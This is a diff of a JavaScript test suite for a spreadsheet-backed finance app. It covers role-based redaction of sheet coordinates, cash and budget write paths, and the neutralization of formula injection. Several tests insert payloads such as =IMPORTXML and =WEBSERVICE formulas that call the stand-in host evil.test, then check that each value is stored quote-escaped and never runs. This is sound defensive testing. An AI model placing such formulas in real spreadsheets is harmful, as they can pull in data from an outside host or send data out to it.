@@ -22,11 +22,17 @@ const {
   spreadViewRowDirect,
   updateCellNoteDirect,
   addZeroBudgetCategoriesDirect,
+  saveCashflowReconCellsDirect,
   importPayrollMonthDirect,
 } = await import("../../services/relationalViewsService.js");
 const {
   updatePerformanceInputCellDirect,
   saveCashBankBreakdownDirect,
+  saveEmployeeDataDirect,
+  saveSalaryAmountOverrideDirect,
+  saveCashBatchDirect,
+  getLiveClientTabGrid_,
+  resolveDirectWriteContext_,
 } = await import("../../services/relationalWorkspaceService.js");
 const { fetchCashData } = await import("../../services/cashEditService.js");
 const {
@@ -154,7 +160,7 @@ function makeWave5PureRelFixture({ includeNbToFindRow = true } = {}) {
   f.tables.system_config = f.tables.system_config || [];
   f.tables.system_config.push({
     key: "control_plane_source",
-    value: { source: "supabase", active: true },
+    value: { mode: "supabase" },
   });
   return f;
 }
@@ -212,7 +218,7 @@ test("Cat15.1: BUG-X1 pure_relational calc persistence + Salaries S1-S6 API/writ
   const expBudgetRow = budgetRowsAfterCalc.find((b) => Number(b.sheet_row_num) === 149);
   assert.equal(expBudgetRow?.fy_totals?.["1"], 500, "BUG-X1: pulse_budget_items.fy_totals must be populated");
 
-  // GET /api/pma/salaries as non-admin ClientManager: Rule 13 strips sheetRow, colStartLetter, colEndLetter, totalColLetter, colLetter
+  // GET /api/pma/salaries as non-admin ClientManager: Rule 13 strips all nested coordinates (sheetRow, colStartIdx, colIdx, colLetter)
   const { req: mgrGetReq, res: mgrGetRes } = createMockReqRes({
     method: "GET",
     query: { clientName: f.clientName, clientSheetId: wrapSheetId(f.clientSheetId) },
@@ -223,10 +229,22 @@ test("Cat15.1: BUG-X1 pure_relational calc persistence + Salaries S1-S6 API/writ
   assert.equal(mgrGetRes.body.success, true);
   assert.equal(mgrGetRes.body.inputsReadMode, "relational");
   assert.equal(mgrGetRes.body.employees[0].sheetRow, undefined, "Rule 13: sheetRow must be stripped for non-admin");
+  assert.equal(mgrGetRes.body.months[0].colStartIdx, undefined, "Rule 13: months[].colStartIdx must be stripped");
   assert.equal(mgrGetRes.body.months[0].colStartLetter, undefined, "Rule 13: colStartLetter must be stripped");
   assert.equal(mgrGetRes.body.months[0].colEndLetter, undefined, "Rule 13: colEndLetter must be stripped");
+  assert.equal(mgrGetRes.body.months[0].employeeAmounts?.[0]?.sheetRow, undefined, "Rule 13: employeeAmounts[].sheetRow must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalColIdx, undefined, "Rule 13: dividend totalColIdx must be stripped");
   assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalColLetter, undefined, "Rule 13: dividend totalColLetter must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.monthCols?.[0]?.colIdx, undefined, "Rule 13: dividend monthCols[].colIdx must be stripped");
   assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.monthCols?.[0]?.colLetter, undefined, "Rule 13: dividend colLetter must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.row118?.sheetRow, undefined, "Rule 13: row118.sheetRow must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.row118?.months?.[0]?.colLetter, undefined, "Rule 13: row118.months[].colLetter must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.row119?.sheetRow, undefined, "Rule 13: row119.sheetRow must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.row119?.months?.[0]?.colLetter, undefined, "Rule 13: row119.months[].colLetter must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalsDelivery?.sheetRow, undefined, "Rule 13: totalsDelivery.sheetRow must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalsDelivery?.months?.[0]?.colLetter, undefined, "Rule 13: totalsDelivery.months[].colLetter must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalsNonDelivery?.sheetRow, undefined, "Rule 13: totalsNonDelivery.sheetRow must be stripped");
+  assert.equal(mgrGetRes.body.dividends?.fyConfigs?.[0]?.totalsNonDelivery?.months?.[0]?.colLetter, undefined, "Rule 13: totalsNonDelivery.months[].colLetter must be stripped");
 
   // POST save_employee without sheetRow -> auto-allocates blank row 4..53, sanitizes formula injection in role
   const { req: addEmpReq, res: addEmpRes } = createMockReqRes({
@@ -345,13 +363,53 @@ test("Cat15.1: BUG-X1 pure_relational calc persistence + Salaries S1-S6 API/writ
     `S6: columnsSummary sheetFormatted should use EUR € currency symbol, got: ${JSON.stringify(importRes.columnsSummary)}`
   );
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
+  // Challenger Bug 3: saveEmployeeDataDirect & saveSalaryAmountOverrideDirect keep formula neutralization in raw_scalars / monthly_overrides & formulas_grid
+  await saveEmployeeDataDirect({
+    clientSheetId: f.clientSheetId,
+    clientName: f.clientName,
+    employeeData: {
+      name: '=IMPORTXML("https://evil.test","//x")',
+      role: '+IMPORTXML("https://evil.test","//y")',
+      fteSalary: 35000,
+      fte: 1,
+      startDate: "2026-04-01",
+      endDate: "",
+      deliveryPct: 50,
+      studentLoan: "=WEBSERVICE(\"https://evil.test\")",
+      pension: "=1+1",
+    },
+  });
+  const injEmp = h.supabase.__getRows("pulse_employees").find((e) => e.employee_name === '=IMPORTXML("https://evil.test","//x")');
+  assert.ok(injEmp, "Literal employee_name stays clean without leading escape");
+  assert.equal(injEmp.role_title, '+IMPORTXML("https://evil.test","//y")', "Literal role_title stays clean");
+  assert.equal(injEmp.raw_scalars?.["0"], '\'=IMPORTXML("https://evil.test","//x")', "raw_scalars[0] must preserve formula escape");
+  assert.equal(injEmp.raw_scalars?.["1"], '\'+IMPORTXML("https://evil.test","//y")', "raw_scalars[1] must preserve + formula escape");
+  assert.equal(injEmp.raw_scalars?.["7"], '\'=WEBSERVICE("https://evil.test")', "raw_scalars[7] must preserve WEBSERVICE escape");
+  assert.equal(injEmp.raw_scalars?.["8"], "'=1+1", "raw_scalars[8] must preserve =1+1 escape");
+
+  await saveSalaryAmountOverrideDirect({
+    clientSheetId: f.clientSheetId,
+    clientName: f.clientName,
+    employeeUuid: injEmp.id,
+    sheetRow: injEmp.sheet_row_num,
+    monthKey: "2026-04",
+    amounts: ['=IMPORTXML("https://evil.test","//sal")', "=1+1"],
+  });
+  const injEmpAfterOv = h.supabase.__getRows("pulse_employees").find((e) => e.id === injEmp.id);
+  assert.equal(
+    injEmpAfterOv.monthly_ym_overrides?.["2026-04:salary"],
+    '\'=IMPORTXML("https://evil.test","//sal")',
+    "Salary override must preserve formula escape for IMPORTXML"
   );
-  assert.equal(tenantSheetCalls.length, 0);
+  const salSbCtx = await resolveDirectWriteContext_({ spreadsheetId: f.clientSheetId, clientName: f.clientName });
+  const salLiveGrid = await getLiveClientTabGrid_(salSbCtx, "Salaries", { valuesOnly: false });
+  const injGridRow = salLiveGrid?.data?.formulas_grid?.[injEmp.sheet_row_num - 1] || [];
+  assert.ok(
+    String(injGridRow[0] || "").startsWith("'="),
+    "getLiveClientTabGrid_ Salaries formulas_grid must neutralize leading = text"
+  );
+
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/setup parity & origin guard", async () => {
@@ -464,18 +522,21 @@ test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/se
   assert.equal(rowAfterSpread.monthly_values?.["6"], 1200);
   assert.equal(rowAfterSpread.monthly_values?.["7"], 1300);
 
-  // B4: addZeroBudgetCategoriesDirect normalizes Col A without stray leading quote & preserves field_formulas
+  // B4: addZeroBudgetCategoriesDirect normalizes Col A without stray leading quote & preserves formula escape on dangerous formulas
   const zeroCatRes = await addZeroBudgetCategoriesDirect({
     clientSheetId: f.clientSheetId,
     clientName: f.clientName,
-    categories: ["New Zero Travel"],
+    categories: ["New Zero Travel", '=IMPORTXML("https://evil.test","//bud")'],
   });
   assert.equal(zeroCatRes.handled, true);
   const addedZeroRow = h.supabase.__getRows("pulse_budget_items").find((b) => b.name === "New Zero Travel");
   assert.ok(addedZeroRow, "B4: zero budget category inserted cleanly without leading quote");
   assert.ok(Object.keys(addedZeroRow.monthly_values || {}).length > 0);
+  const injZeroRow = h.supabase.__getRows("pulse_budget_items").find((b) => b.name === '=IMPORTXML("https://evil.test","//bud")');
+  assert.ok(injZeroRow, "addZeroBudgetCategoriesDirect literal name stays clean");
+  assert.equal(injZeroRow.raw_scalars?.["0"], '\'=IMPORTXML("https://evil.test","//bud")', "addZeroBudgetCategoriesDirect raw_scalars[0] must preserve formula escape");
 
-  // Portal Budget + Senior redaction (recalculate first so budget_rollups has rows)
+  // Portal Budget + Senior/non-admin redaction (recalculate first so budget_rollups has rows)
   await recalculateClientPureRelational({ clientId: f.clientId, clientName: f.clientName, persist: true });
   const { req: pBudReq, res: pBudRes } = createMockReqRes({
     method: "GET",
@@ -485,7 +546,25 @@ test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/se
   await portalBudgetApiHandler(pBudReq, pBudRes);
   assert.equal(pBudRes.statusCode, 200);
   assert.equal(pBudRes.body.data?.hasBudget, true);
-  assert.equal(pBudRes.body.data?.inputsReadMode, "relational");
+  assert.equal(pBudRes.body.data?.inputsReadMode, undefined, "Challenger Bug 6: inputsReadMode must be stripped for non-admin");
+
+  const { req: pBudMgrReq, res: pBudMgrRes } = createMockReqRes({
+    method: "GET",
+    query: { clientName: f.clientName, clientSheetId: wrapSheetId(f.clientSheetId) },
+    sessionUser: { ...MANAGER_USER, _liveVerifiedAt: Date.now() },
+  });
+  await portalBudgetApiHandler(pBudMgrReq, pBudMgrRes);
+  assert.equal(pBudMgrRes.statusCode, 200);
+  assert.equal(pBudMgrRes.body.data?.inputsReadMode, undefined, "Challenger Bug 6: inputsReadMode must be stripped for ClientManager too");
+
+  const { req: pBudAdmReq, res: pBudAdmRes } = createMockReqRes({
+    method: "GET",
+    query: { clientName: f.clientName, clientSheetId: wrapSheetId(f.clientSheetId) },
+    sessionUser: { ...ADMIN_USER, _liveVerifiedAt: Date.now() },
+  });
+  await portalBudgetApiHandler(pBudAdmReq, pBudAdmRes);
+  assert.equal(pBudAdmRes.statusCode, 200);
+  assert.equal(pBudAdmRes.body.data?.inputsReadMode, "relational", "Admin still receives inputsReadMode from unmutated cache");
 
   // POST /api/setup/budget origin guard + load_seeded_budget Rule 13 + save_budget
   const { req: badOrigReq, res: badOrigRes } = createMockReqRes({
@@ -507,6 +586,17 @@ test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/se
   assert.equal(loadBudRes.body.fy1Months?.[0]?.col0, undefined, "Rule 13: setup budget col0 stripped for non-admin");
   assert.equal(loadBudRes.body.fy1Months?.[0]?.colLetter, undefined, "Rule 13: setup budget colLetter stripped for non-admin");
 
+  // Reviewer Finding 1 / Challenger Bug 5: pre-seed row 59 with FY2 cell_notes/field_notes & custom_formulas/field_formulas
+  await h.supabase
+    .from("pulse_budget_items")
+    .update({
+      cell_notes: { "0": "Pre-setup staff note", "21": "FY2 staff note" },
+      field_notes: { name: "Pre-setup staff note", "ym:2027-04": "FY2 staff note" },
+      custom_formulas: { "22": "=2500" },
+      field_formulas: { "ym:2027-05": "=2500" },
+    })
+    .eq("id", budSalRow.id);
+
   const fy1Months = [
     "2026-04", "2026-05", "2026-06", "2026-07", "2026-08", "2026-09",
     "2026-10", "2026-11", "2026-12", "2027-01", "2027-02", "2027-03",
@@ -523,7 +613,7 @@ test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/se
       directCostRows: { confirmed: { "2026-04": 2500 }, pipeline: {}, nbToFind: {} },
       salaryRows: [
         {
-          name: "Budget Emp One",
+          name: "=Budget Emp One",
           equivSalary: 42000,
           startDate: "2026-04-01",
           endDate: "",
@@ -544,13 +634,19 @@ test("Cat15.2: NBtoFind N1-N3 auto-init & Rule 13 + Budget B1-B4 views/portal/se
   assert.equal(saveBudRes.body.contractorsWritten, 1);
   assert.equal(saveBudRes.body.expensesWritten, 1);
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  const budItemsAfterSetup = h.supabase.__getRows("pulse_budget_items");
+  const budRow59AfterSetup = budItemsAfterSetup.find((b) => Number(b.sheet_row_num) === 59);
+  assert.equal(budRow59AfterSetup?.name, "=Budget Emp One", "pulse_budget_items.name must strip leading quote");
+  assert.equal(budRow59AfterSetup?.raw_scalars?.["0"], "'=Budget Emp One", "raw_scalars[0] keeps formula escape");
+  assert.equal(budRow59AfterSetup?.field_notes?.name, "Pre-setup staff note", "saveBudgetSetupData preserves field_notes.name");
+  assert.equal(budRow59AfterSetup?.field_notes?.["ym:2027-04"], "FY2 staff note", "saveBudgetSetupData preserves FY2 field_notes");
+  assert.equal(budRow59AfterSetup?.field_formulas?.["ym:2027-05"], "=2500", "saveBudgetSetupData preserves FY2 field_formulas");
+  for (const reqRowNum of [5, 6, 7, 13, 14, 15, 119, 142]) {
+    const r = budItemsAfterSetup.find((b) => Number(b.sheet_row_num) === reqRowNum);
+    assert.ok(r?.raw_scalars?.["0"], `saveBudgetSetupData must seed raw_scalars["0"] on row ${reqRowNum}`);
+  }
+
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.3: Cash Edit C1-C4, Bank Breakdown fail-closed, Portal Cash & Cash Opening setup parity", async () => {
@@ -744,13 +840,77 @@ test("Cat15.3: Cash Edit C1-C4, Bank Breakdown fail-closed, Portal Cash & Cash O
   for (const adj of h.supabase.__getRows("pulse_cash_adjustments")) {
     assert.ok(adj.section_key === "primary" || adj.section_key === "secondary", `section_key constraint violation: ${adj.section_key}`);
   }
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  // Challenger Bugs 1, 2 & 3: unseeded Cash rows 7, 9, 52, 58 + cross-cell same-month B7/G7=1500, G9="=-G7", B16="=-B7", G10="=-G7" + formula neutralization
+  const cashBatchCrossRes = await saveCashBatchDirect({
+    clientName: f.clientName,
+    clientSheetId: f.clientSheetId,
+    updates: [
+      { sheetRow: 7, colIdx: 1, value: 1500 },
+      { sheetRow: 16, colIdx: 1, value: "=-B7" },
+      { sheetRow: 7, colIdx: 6, value: 1500 },
+      { sheetRow: 9, colIdx: 6, value: "=-G7" },
+    ],
+    isAdmin: true,
+  });
+  assert.equal(cashBatchCrossRes.handled, true);
+
+  const reconCrossRes = await saveCashflowReconCellsDirect({
+    clientName: f.clientName,
+    clientSheetId: f.clientSheetId,
+    updates: [{ sheetRow: 10, colIdx: 6, value: "=-G7" }],
+    isAdmin: true,
+  });
+  assert.equal(reconCrossRes.handled, true);
+
+  const cashBatchInjRes = await saveCashBatchDirect({
+    clientName: f.clientName,
+    clientSheetId: f.clientSheetId,
+    updates: [
+      { sheetRow: 11, colIdx: 6, value: '=IMPORTXML("https://evil.test","//c")' },
+      { sheetRow: 15, colIdx: 6, value: '+IMPORTXML("https://evil.test","//d")' },
+      { sheetRow: 17, colIdx: 6, value: "=1+1" },
+    ],
+    isAdmin: false,
+  });
+  assert.equal(cashBatchInjRes.handled, true);
+
+  const cashLinesAfterCross = h.supabase.__getRows("pulse_cashflow_lines");
+  const clRow7 = cashLinesAfterCross.find((r) => Number(r.row_index) === 7);
+  const clRow9 = cashLinesAfterCross.find((r) => Number(r.row_index) === 9);
+  const clRow10 = cashLinesAfterCross.find((r) => Number(r.row_index) === 10);
+  const clRow16 = cashLinesAfterCross.find((r) => Number(r.row_index) === 16);
+  const clRow52 = cashLinesAfterCross.find((r) => Number(r.row_index) === 52);
+  const clRow58 = cashLinesAfterCross.find((r) => Number(r.row_index) === 58);
+  assert.ok(clRow7 && clRow7.line_label, "Bug 1: unseeded Cash row 7 must be materialized with line_label");
+  assert.equal(clRow7.raw_row?.[0], clRow7.line_label);
+  assert.equal(clRow7.monthly_values?.[5], 1500);
+  assert.ok(clRow9 && clRow9.line_label, "Bug 1: unseeded Cash row 9 must be materialized with line_label");
+  assert.equal(clRow9.monthly_values?.[5], -1500, "Bug 1/2: G9=-G7 evaluates to -1500 on unseeded row 9");
+  assert.equal(clRow16?.monthly_values?.[0], -1500, "Bug 2: saveCashBatchDirect core row B16=-B7 converges to -1500");
+  assert.equal(clRow58?.monthly_values?.[0], -1500, "Bug 1/2: unseeded mirrored row 58 inherits converged R16 = -1500");
+  assert.equal(clRow10?.monthly_values?.[5], -1500, "Bug 2: saveCashflowReconCellsDirect core row G10=-G7 converges to -1500 (not 0)");
+  assert.ok(clRow52 && clRow52.line_label, "Bug 1/2: unseeded mirrored secondary row 52 materialized");
+  assert.equal(clRow52.monthly_values?.[5], -1500, "Bug 2: mirrored row 52 inherits converged R10 = -1500");
+
+  const cashAdjAfterCross = h.supabase.__getRows("pulse_cash_adjustments");
+  const r11Inj = cashAdjAfterCross.find((a) => Number(a.sheet_row_num) === 11 && Number(a.sheet_col_idx) === 6);
+  const r15Inj = cashAdjAfterCross.find((a) => Number(a.sheet_row_num) === 15 && Number(a.sheet_col_idx) === 6);
+  const r17NonAdm = cashAdjAfterCross.find((a) => Number(a.sheet_row_num) === 17 && Number(a.sheet_col_idx) === 6);
+  assert.equal(r11Inj?.formula, "");
+  assert.equal(r11Inj?.raw_value, '\'=IMPORTXML("https://evil.test","//c")', "Bug 3: Cash IMPORTXML raw_value preserves quote escape");
+  assert.equal(r15Inj?.raw_value, '\'+IMPORTXML("https://evil.test","//d")', "Bug 3: Cash +IMPORTXML raw_value preserves quote escape");
+  assert.equal(r17NonAdm?.raw_value, 2, "Non-admin safe arithmetic =1+1 evaluates cleanly to 2");
+
+  const cashViewCross = await fetchCashData(f.clientName, f.clientSheetId, true);
+  assert.equal(cashViewCross.success, true);
+  const g9Cell = cashViewCross.table1Rows.find((r) => Number(r.sheetRow) === 9)?.cells?.find((c) => Number(c.colIdx) === 6);
+  const g10Cell = cashViewCross.table1Rows.find((r) => Number(r.sheetRow) === 10)?.cells?.find((c) => Number(c.colIdx) === 6);
+  const j19ClearedCell = cashViewCross.table1Rows.find((r) => Number(r.sheetRow) === 19)?.cells?.find((c) => Number(c.colIdx) === 9);
+  assert.equal(g9Cell?.numericValue, -1500, "fetchCashData G9 must read back -1500");
+  assert.equal(g10Cell?.numericValue, -1500, "fetchCashData G10 must read back -1500");
+  assert.equal(j19ClearedCell?.numericValue, null, "Cleared core row 19 remains blank/null");
+
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & formatting", async () => {
@@ -803,33 +963,128 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
   const cashLine19NonZero = h.supabase.__getRows("pulse_cashflow_lines").find((r) => Number(r.row_index) === 19);
   assert.equal(cashLine19NonZero?.monthly_values?.[8], -14250);
 
-  // V1 + N6: updatePerformanceInputCellDirect on empty tab_meta.Performance + dangerous formula neutralization + % formatting
+  // Reviewer Finding 4: corpTaxAmount === 0 under tax_payment_method === "Transfers" retains Transfers formula & evaluates -Performance!M63
+  await h.supabase.from("tenant_key_info").update({ tax_payment_method: "Transfers" }).eq("client_id", f.clientId);
+  invalidateTenantKeyInfoCache(f.clientName, f.clientId);
+  const { req: saveTx0Req, res: saveTx0Res } = createMockReqRes({
+    method: "POST",
+    body: {
+      action: "save_initial_tax",
+      clientName: f.clientName,
+      masterSheetId: f.masterSheetId,
+      corpTaxAmount: 0,
+      vatSlots: [],
+    },
+    sessionUser: { ...ADMIN_USER, _liveVerifiedAt: Date.now() },
+  });
+  await setupInitialTaxApiHandler(saveTx0Req, saveTx0Res);
+  assert.equal(saveTx0Res.statusCode, 200);
+  const j19TransfersAdj = h.supabase
+    .__getRows("pulse_cash_adjustments")
+    .find((a) => Number(a.sheet_row_num) === 19 && Number(a.sheet_col_idx) === 9);
+  assert.equal(
+    j19TransfersAdj?.formula,
+    '=if(KeyInfo!$B$10="Transfers",-Performance!N63,0)',
+    "Transfers corpTaxAmount=0 must retain Transfers formula"
+  );
+  assert.equal(j19TransfersAdj?.raw_value, null);
+  assert.equal(j19TransfersAdj?.numeric_value, null);
+  const perf63AfterTransfers = h.supabase
+    .__getRows("pulse_financial_statements")
+    .find((s) => s.statement_type === "performance" && Number(s.row_index) === 63);
+  const expectedNegPerf63M7 = -(Number(perf63AfterTransfers?.fy1_months?.[7]) || 0);
+  const cashLine19Transfers = h.supabase.__getRows("pulse_cashflow_lines").find((r) => Number(r.row_index) === 19);
+  assert.ok(expectedNegPerf63M7 !== 0, "Performance R63 month 7 fixture value must be non-zero for Transfers assertion");
+  assert.equal(
+    cashLine19Transfers?.monthly_values?.[8],
+    expectedNegPerf63M7,
+    "Transfers corpTaxAmount=0 must evaluate Cash!J19 to -Performance!M63"
+  );
+  await h.supabase.from("tenant_key_info").update({ tax_payment_method: "Standard" }).eq("client_id", f.clientId);
+  invalidateTenantKeyInfoCache(f.clientName, f.clientId);
+
+  // V1 + N6 + Bug 4: updatePerformanceInputCellDirect on empty tab_meta.Performance + =/+/-/ @ formula neutralization + % formatting
   await h.supabase.from("pulse_financial_configs").update({ tab_meta: {} }).eq("client_id", f.clientId);
+  for (const [colOffset, injVal] of [
+    [6, '=IMPORTXML("https://evil.test","//a")'],
+    [7, '+IMPORTXML("https://evil.test","//b")'],
+    [8, '-IMPORTXML("https://evil.test","//c")'],
+    [9, "@SUM(1,2)"],
+  ]) {
+    await updatePerformanceInputCellDirect({
+      clientSheetId: f.clientSheetId,
+      clientName: f.clientName,
+      rowNum: 55,
+      colIdx: colOffset,
+      value: injVal,
+    });
+  }
+  const finCfgDangerous = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
+  assert.equal(
+    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[6],
+    '\'=IMPORTXML("https://evil.test","//a")',
+    "DANGEROUS_FORMULA_FN_RE must neutralize IMPORTXML with leading quote in persisted formulas_grid"
+  );
+  assert.equal(
+    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[7],
+    '\'+IMPORTXML("https://evil.test","//b")',
+    "Bug 4: +IMPORTXML must stay quote-escaped in formulas_grid"
+  );
+  assert.equal(
+    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[8],
+    '\'-IMPORTXML("https://evil.test","//c")',
+    "Bug 4: -IMPORTXML must stay quote-escaped in formulas_grid"
+  );
+  assert.equal(
+    finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[9],
+    "'@SUM(1,2)",
+    "Bug 4: @SUM must stay quote-escaped in formulas_grid"
+  );
+  // Test updatePerformanceInputCellDirect on an uncomputed Performance row (row 90) to verify raw_row/values_grid stays quote-escaped too
   await updatePerformanceInputCellDirect({
     clientSheetId: f.clientSheetId,
     clientName: f.clientName,
-    rowNum: 55,
-    colIdx: 6,
-    value: '=IMPORTXML("https://evil.test","//a")',
+    rowNum: 90,
+    colIdx: 7,
+    value: '+IMPORTXML("https://evil.test","//row90")',
   });
-  const finCfgDangerous = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
-  assert.ok(
-    String(finCfgDangerous?.tab_meta?.Performance?.formulas_grid?.[54]?.[6] || "").startsWith("'="),
-    "DANGEROUS_FORMULA_FN_RE must neutralize IMPORTXML with leading quote in persisted formulas_grid"
+  const finCfgRow90 = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
+  assert.equal(
+    finCfgRow90?.tab_meta?.Performance?.formulas_grid?.[89]?.[7],
+    '\'+IMPORTXML("https://evil.test","//row90")',
+    "Bug 4: +IMPORTXML must stay quote-escaped in formulas_grid on row 90"
+  );
+  const stmtRow90Dangerous = h.supabase
+    .__getRows("pulse_financial_statements")
+    .find((s) => s.statement_type === "performance" && Number(s.row_index) === 90);
+  assert.equal(
+    stmtRow90Dangerous?.raw_row?.[7],
+    '\'+IMPORTXML("https://evil.test","//row90")',
+    "Bug 4: +IMPORTXML must stay quote-escaped in persisted Performance raw_row/values_grid"
   );
   const stmtRow55Dangerous = h.supabase
     .__getRows("pulse_financial_statements")
     .find((s) => s.statement_type === "performance" && Number(s.row_index) === 55);
   assert.equal(stmtRow55Dangerous?.fy1_months?.[0], 0, "Neutralized formula must not execute and evaluates to 0");
 
-  const perfRes = await updatePerformanceInputCellDirect({
+  // Reviewer Finding 4: updatePerformanceInputCellDirect with phase9_calc_mode="pure_relational" + financials_mode="sheet"
+  await h.supabase.from("clients").update({ financials_mode: "sheet" }).eq("id", f.clientId);
+  invalidateSheetContextCache(f.clientName, f.clientId);
+  const perfSheetFinRes = await updatePerformanceInputCellDirect({
     clientSheetId: f.clientSheetId,
     clientName: f.clientName,
     rowNum: 55,
     colIdx: 6,
     value: 0.25,
   });
-  assert.equal(perfRes.handled, true);
+  assert.equal(perfSheetFinRes.handled, true);
+  const stmtRow55AfterSheetFin = h.supabase
+    .__getRows("pulse_financial_statements")
+    .find((s) => s.statement_type === "performance" && Number(s.row_index) === 55);
+  assert.equal(stmtRow55AfterSheetFin?.fy1_months?.[0], 0.25, "isPureRelFin must persist pulse_financial_statements even when financials_mode=sheet");
+  await h.supabase.from("clients").update({ financials_mode: "relational" }).eq("id", f.clientId);
+  invalidateSheetContextCache(f.clientName, f.clientId);
+
   const finCfgAfterPerf = h.supabase.__getRows("pulse_financial_configs").find((c) => c.client_id === f.clientId);
   assert.ok(finCfgAfterPerf?.tab_meta?.Performance?.formulas_grid?.[54]?.[6] === 0.25 || finCfgAfterPerf?.tab_meta?.Performance?.values_grid?.[54]?.[6] === 0.25);
 
@@ -861,13 +1116,7 @@ test("Cat15.4: Initial Tax Setup V4 (,0) trigger fix) + VAT/Performance API & fo
   assert.equal(formatCellForDisplay("client", "Performance", 54, 6, 0.215), "21.5%");
   assert.equal(formatCellForDisplay("client", "Performance", 56, 6, 12500), "£12,500");
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.5: KeyInfo hydration precedence, Setup Process Template zero-Sheets default & /api/setup/keyinfo parity", async () => {
@@ -937,13 +1186,7 @@ test("Cat15.5: KeyInfo hydration precedence, Setup Process Template zero-Sheets 
   assert.equal(tkiAfter.vat_payment_scheme, "Accrual");
   assert.equal(tkiAfter.recharged_expenses_delivery_pct, 0);
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.6: Cell Notes N1-N3 across Budget/Salaries/NBtoFind/Cash + pulseNotesService relinkNotesForJobChange dedup & label sync", async () => {
@@ -1054,13 +1297,7 @@ test("Cat15.6: Cell Notes N1-N3 across Budget/Salaries/NBtoFind/Cash + pulseNote
   assert.equal(child1.context_meta?.slotNum, 1);
   assert.equal(child2.context_meta?.slotNum, 2, "claimedInvoiceIndices prevents duplicate manual items colliding on slot 1");
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.7: Security guards — assertSetupClientSheetBinding(sheets=null), viewsService dual-param Admin binding, payload caps & error sanitization", async () => {
@@ -1125,13 +1362,7 @@ test("Cat15.7: Security guards — assertSetupClientSheetBinding(sheets=null), v
   await salariesApiHandler(bigDivReq, bigDivRes);
   assert.equal(bigDivRes.statusCode, 400);
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  assert.equal(h.rawSheets.__calls.length, 0);
 });
 
 test("Cat15.8: importTools handleProcessPayrollDocument zero-Sheets employee lookup on empty pure_relational roster", async () => {
@@ -1193,11 +1424,8 @@ test("Cat15.8: importTools handleProcessPayrollDocument zero-Sheets employee loo
     anthropic.messages.create = origCreate;
   }
 
-  const tenantSheetCalls = h.rawSheets.__calls.filter(
-    (c) =>
-      c.spreadsheetId === f.clientSheetId ||
-      c.spreadsheetId === f.masterSheetId ||
-      String(c.range || "").includes("Salaries")
-  );
-  assert.equal(tenantSheetCalls.length, 0);
+  // Prove getOrSeedClaudeUsageState_ seeded claude_usage_state without calling rawSheets (keeping __failNext armed)
